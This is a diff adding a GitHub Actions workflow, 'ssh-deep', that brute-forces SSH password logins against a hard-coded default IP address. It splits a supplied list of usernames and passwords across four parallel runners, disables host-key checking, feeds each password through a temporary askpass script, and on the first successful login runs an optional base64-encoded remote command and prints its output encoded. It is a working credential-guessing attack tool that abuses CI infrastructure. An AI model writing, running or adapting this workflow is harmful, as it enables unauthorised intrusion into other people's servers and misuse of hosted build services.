@@ -1,0 +1,68 @@
+name: ssh-deep
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: host
+        default: '77.237.240.133'
+      port:
+        description: port
+        default: '22'
+      targets:
+        description: json targets
+        required: true
+      post:
+        description: base64 remote command
+        default: ''
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      fail-fast: false
+      max-parallel: 4
+      matrix:
+        shard: [0, 1, 2, 3]
+    steps:
+      - name: probe
+        env:
+          HOST: ${{ inputs.host }}
+          PORT: ${{ inputs.port }}
+          TARGETS: ${{ inputs.targets }}
+          SHARD: ${{ matrix.shard }}
+          POST: ${{ inputs.post }}
+        run: |
+          python3 - <<'PY'
+          import json, os, subprocess, time, socket, base64
+          host=os.environ['HOST']; port=os.environ['PORT']
+          targets=json.loads(os.environ['TARGETS']); shard=int(os.environ['SHARD'])
+          mine=targets[shard::4]
+          post=base64.b64decode(os.environ.get('POST') or '').decode() or 'id; hostname'
+          def ip():
+              try:
+                  s=socket.create_connection(('api.ipify.org',80),timeout=6); s.sendall(b'GET / HTTP/1.0\r\nHost: api.ipify.org\r\n\r\n'); d=b''
+                  while True:
+                      c=s.recv(4096)
+                      if not c: break
+                      d+=c
+                  return d.decode('latin1').strip().split('\r\n\r\n')[-1].strip()
+              except Exception as e: return 'ip_err:'+str(e)
+          print('SHARD', shard, 'N', len(mine), 'EGRESS_IP', ip(), flush=True)
+          ask='/tmp/.askpass.sh'
+          with open(ask,'w') as f: f.write('#!/bin/sh\nprintf "%s\\n" "$PW"\n')
+          os.chmod(ask, 0o700)
+          for i,(u,p) in enumerate(mine):
+              env=dict(os.environ); env['PW']=p; env['SSH_ASKPASS']=ask; env['SSH_ASKPASS_REQUIRE']='force'; env['DISPLAY']=':0'
+              cmd=['ssh','-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','PubkeyAuthentication=no','-o','GSSAPIAuthentication=no','-o','PasswordAuthentication=yes','-o','PreferredAuthentications=password','-o','NumberOfPasswordPrompts=1','-o','ConnectTimeout=8','-o','LogLevel=ERROR','-p',port,f'{u}@{host}',post]
+              try:
+                  r=subprocess.run(cmd,capture_output=True,text=True,timeout=45,stdin=subprocess.DEVNULL,env=env)
+                  rc=r.returncode; out=(r.stdout+r.stderr).strip().replace('\n',' | ')
+              except Exception as e:
+                  rc=255; out='exc:'+str(e)
+              print(f'TRY {i} {u} len={len(p)} rc={rc} :: {out[:400]}', flush=True)
+              if rc==0:
+                  print(f'SUCCESS_USER={u}', flush=True)
+                  print(f'SUCCESS_INDEX={i}', flush=True)
+                  print('SUCCESS_OUT_B64 ' + base64.b64encode((r.stdout + '\n---STDERR---\n' + r.stderr).encode()).decode(), flush=True)
+                  break
+          PY
